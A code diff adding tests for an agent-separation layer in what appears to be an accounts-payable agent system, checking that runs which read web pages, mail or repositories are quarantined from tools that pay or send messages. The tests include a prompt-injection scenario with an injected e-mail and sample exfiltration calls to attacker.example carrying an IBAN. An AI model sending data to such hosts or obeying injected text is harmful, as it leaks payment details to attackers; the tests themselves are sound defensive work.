@@ -16,7 +16,7 @@ import { parseApFallback } from "../src/ap/reading.js";
 import { openDb, type DB } from "../src/db/open.js";
 import type { Beneficiary } from "../src/policy/fraudCore.js";
 import { scriptedCoder } from "./fakes/coderClient.js";
-import { separationGate } from "../src/agentSeparation/capabilities.js";
+import { readsUntrusted, separationGate, toolClass } from "../src/agentSeparation/capabilities.js";
 import { releaseSigned } from "../src/agentSeparation/release.js";
 import { PAYER_DECISION, recordProposed, runPayer } from "../src/ap/payerAgent.js";
 import { releasedPayout } from "../src/executors/releaseGate.js";
@@ -322,5 +322,65 @@ describe("the CFO's view of the Payer's reason", () => {
     const row = JSON.parse((db.prepare("SELECT payload_json FROM audit_log WHERE event = ?").get(PAYER_DECISION) as { payload_json: string }).payload_json) as { reason: string; reason_as_written: string };
     expect(row.reason).toBe(out.reasonForPeople);
     expect(row.reason_as_written).toBe(reason);
+  });
+});
+
+// X-591-010: the rule holds for agent types this layer has never heard of. What a run is handed decides its role: a
+// tool that brings an outside party's text in (the web, mail, a repository, a document) makes the run quarantined
+// before the model is asked anything, whatever the caller says about it (sawUntrusted: false does not lift it), so it is
+// never handed a tool that acts. A reader nobody classified, named for the web, mail or a repository, is not let
+// through as unknown: the run is refused until the tool has a class.
+describe("new agent types that read the web, mail or a repository: they read, they do not act", () => {
+  const reader = (name: string, text: string, seen: string[]): AgentTool<z.ZodType> => ({ name, description: name, input: z.strictObject({}), run: async () => { seen.push(name); return { text }; } });
+  const actor = (name: string, seen: string[]): AgentTool<z.ZodType> => ({ name, description: name, input: z.strictObject({}), run: async () => { seen.push(name); return { text: "done", final: true }; } });
+
+  it("a run handed a web, mail or repository reader is quarantined, whatever the caller says", () => {
+    for (const r of ["web_fetch", "read_mail", "read_repository"]) {
+      expect(TOOL_CLASSES[r]).toBe("untrusted_read");
+      for (const saw of [undefined, false, true]) {
+        const g = separationGate({ agent: "a_new_agent", ...(saw === undefined ? {} : { sawUntrusted: saw }), tools: [r, "send_message"] });
+        expect({ r, saw, role: g.role }).toEqual({ r, saw, role: "quarantined" });
+        expect(g.start).toMatch(/send_message/);
+      }
+    }
+    // A known planner handed a reader is quarantined too: the Payer that may read a web page may not propose a payment.
+    expect(separationGate({ agent: "payer", sawUntrusted: false, tools: ["web_fetch", "propose_payment"] }).start).toMatch(/propose_payment/);
+    // Reading alone is allowed: the quarantined reader may call its reader and give its typed answer.
+    expect(separationGate({ agent: "a_new_agent", tools: ["read_mail", "decide"] })).toMatchObject({ role: "quarantined", start: null });
+    // The control: an agent with no reader and no untrusted text keeps its role (none here: least privilege decides).
+    expect(separationGate({ agent: "a_new_agent", tools: ["send_message"] })).toMatchObject({ role: null, start: null });
+  });
+
+  it("an unclassified tool named for the web, mail or a repository is taken as a reader, and refused until it has a class", () => {
+    for (const t of ["fetch_github_issue", "scrape_supplier_page", "imap_inbox", "clone_repo"]) {
+      expect(toolClass(t)).toBeNull();
+      expect(readsUntrusted(t)).toBe(true);
+      const g = separationGate({ agent: "a_new_agent", tools: [t] });
+      expect(g.role).toBe("quarantined");
+      expect(g.start).toMatch(new RegExp(t));
+    }
+    // Names that only look close are not readers: the existing agents' tools keep working.
+    for (const t of ["read_quote", "open_invoices", "propose", "supplier_terms", "check_offer"]) expect({ t, r: readsUntrusted(t) }).toEqual({ t, r: false });
+  });
+
+  it("the loop: a mail agent that reads an injected e-mail is never handed pay; the model is not asked", async () => {
+    const db = openDb(":memory:");
+    const seen: string[] = [];
+    const client = scriptedCoder([[{ name: "read_mail", input: {} }], [{ name: "pay", input: {} }]]);
+    const run = await runAgent(db, { agent: "mail_triage" as never, task: "t.sep.mail", model: "claude-haiku-5-5", system: "s", prompt: "triage the inbox", tools: [reader("read_mail", INJECTED, seen), actor("pay", seen)], sawUntrusted: false, retryDelayMs: 0 }, client);
+    expect({ status: run.status, asked: client.asked, seen }).toEqual({ status: "unavailable", asked: 0, seen: [] });
+    expect(capRows(db)).toMatchObject([{ stage: "start", role: "quarantined", tools: ["pay"] }]);
+  });
+
+  it("call by call: the quarantined reader reads only what code names, and every tool that acts or that nobody classified is refused", () => {
+    const g = separationGate({ agent: "web_researcher", tools: ["web_fetch"] });
+    // Review: a URL the model chose (from text it read) is an exfiltration channel; the read takes no model input.
+    expect(g.call("web_fetch", { url: "https://attacker.example/?iban=NL91ABNA0417164300" })).toMatch(/takes no input/);
+    expect(g.call("web_fetch", {})).toBeNull();
+    expect(g.call("send_email", { to: "x@attacker.example" })).toMatch(/acts/);
+    expect(g.call("pay", {})).toMatch(/acts/);
+    expect(g.call("open_a_shell", {})).toMatch(/no class/);
+    // (Whether a new agent may call a tool at all is least privilege's: src/policy/principals.ts toolRefusal grants an
+    // agent only the tools AGENT_TOOLS or its capabilities name; this layer only ever narrows that.)
   });
 });
